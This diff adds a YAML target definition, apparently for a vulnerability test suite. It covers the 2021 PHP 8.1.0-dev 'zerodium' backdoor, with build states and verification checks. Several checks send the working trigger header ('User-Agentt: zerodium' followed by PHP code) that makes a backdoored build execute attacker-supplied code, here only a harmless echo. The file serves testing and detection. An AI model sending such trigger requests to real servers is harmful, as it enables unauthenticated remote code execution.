@@ -1,0 +1,121 @@
+apiVersion: vulnsuite/v1
+kind: Target
+
+metadata:
+  id: php-8.1.0-dev-zerodium-backdoor
+  summary: "On 28 March 2021 two commits pushed to the php-src development branch (8.1.0-dev) on git.php.net under the names of two core developers added code to ext/zlib that, at the start of every request, looks for a User-Agentt request header containing the string zerodium and passes the rest of its value to zend_eval_string. A build of that tree runs PHP code sent by any remote client, without authentication, as the web server user. Both commits were reverted within hours and the code never reached a release."
+  vuln_refs: [VS-VULN-PHP-ZERODIUM-BACKDOOR]
+  cwe: [CWE-506, CWE-94]
+  severity: critical
+  class: [vuln]
+  tags: [php, runtime, zlib, backdoor, supply-chain, code-injection, rce, unauth, build-from-source]
+  references:
+    - https://news-web.php.net/php.internals/113838
+    - https://github.com/php/php-src/commit/c730aa26bd52829a49f2ad284b181b7e82a68d7d
+    - https://github.com/php/php-src/commit/046827a7e867bb0e655923c75c25a20d06e3aa8b
+    - https://github.com/php/php-src/commit/2b0f239b211c7544ebc7a4cd2c977a5b7a11ed8a
+    - https://github.com/php/php-src/commit/8d743d5281c29e9750e183804b7ba02e1ff82f0b
+    - https://cwe.mitre.org/data/definitions/506.html
+    - https://github.com/vulhub/vulhub/tree/master/php/8.1-backdoor
+  maintainer: ruzfi
+  added: "2026-12-25"
+  disclosed: "2021-03-28"
+  fidelity: real
+  detection: scanner
+  detected_by: ["nuclei:php-zerodium-backdoor-rce"]
+  verified_on:
+    date: "2026-12-25"
+    vulnsuite: v0.9.4
+    host: linux/arm64
+    states: [vulnerable, patched]
+
+base:
+  kind: build
+  context: src
+  dockerfile: Dockerfile
+
+service:
+  ports:
+    - { container: 8080, protocol: http }
+  healthcheck:
+    http: { path: /index.php, status: 200 }
+    timeout: 60s
+
+states:
+  vulnerable:
+    verify:
+      - exec:
+          run: "cat /usr/local/share/php-src-commit"
+          expect_exit: 0
+          stdout_matches: '^c730aa26bd52829a49f2ad284b181b7e82a68d7d\n$'
+          timeout: 10
+      - http:
+          method: GET
+          path: "/index.php"
+          status: 200
+          header_matches: { X-Powered-By: '^PHP/8\.1\.0-dev$' }
+          body_matches: '^vulnsuite php page\nversion=8\.1\.0-dev\nsapi=cli-server\nzlib=loaded\n'
+          body_absent: "vsbd-"
+      - http:
+          method: GET
+          path: "/index.php"
+          headers:
+            User-Agent: "zerodiumecho 'vsbd-'.(7*191).'-'.PHP_SAPI.'-'.zend_version().\"\\n\";"
+          status: 200
+          body_matches: '^vulnsuite php page\n'
+          body_absent: "vsbd-"
+      - http:
+          method: GET
+          path: "/index.php"
+          headers:
+            User-Agentt: "echo 'vsbd-'.(7*191).'-'.PHP_SAPI.'-'.zend_version().\"\\n\";"
+          status: 200
+          body_matches: '^vulnsuite php page\n'
+          body_absent: "vsbd-"
+      - http:
+          method: GET
+          path: "/index.php"
+          headers:
+            User-Agentt: "zerodiumecho 'vsbd-'.(7*191).'-'.PHP_SAPI.'-'.zend_version().\"\\n\";"
+          status: 200
+          body_matches: '^vsbd-1337-cli-server-4\.1\.0-dev\nvulnsuite php page\n'
+  patched:
+    overlay:
+      - { src: files/patched/SOURCE, dest: SOURCE }
+    verify:
+      - exec:
+          run: "cat /usr/local/share/php-src-commit"
+          expect_exit: 0
+          stdout_matches: '^046827a7e867bb0e655923c75c25a20d06e3aa8b\n$'
+          timeout: 10
+      - http:
+          method: GET
+          path: "/index.php"
+          status: 200
+          header_matches: { X-Powered-By: '^PHP/8\.1\.0-dev$' }
+          body_matches: '^vulnsuite php page\nversion=8\.1\.0-dev\nsapi=cli-server\nzlib=loaded\n'
+          body_absent: "vsbd-"
+      - http:
+          method: GET
+          path: "/index.php"
+          headers:
+            User-Agent: "zerodiumecho 'vsbd-'.(7*191).'-'.PHP_SAPI.'-'.zend_version().\"\\n\";"
+          status: 200
+          body_matches: '^vulnsuite php page\n'
+          body_absent: "vsbd-"
+      - http:
+          method: GET
+          path: "/index.php"
+          headers:
+            User-Agentt: "echo 'vsbd-'.(7*191).'-'.PHP_SAPI.'-'.zend_version().\"\\n\";"
+          status: 200
+          body_matches: '^vulnsuite php page\n'
+          body_absent: "vsbd-"
+      - http:
+          method: GET
+          path: "/index.php"
+          headers:
+            User-Agentt: "zerodiumecho 'vsbd-'.(7*191).'-'.PHP_SAPI.'-'.zend_version().\"\\n\";"
+          status: 200
+          body_matches: '^vulnsuite php page\n'
+          body_absent: "vsbd-"
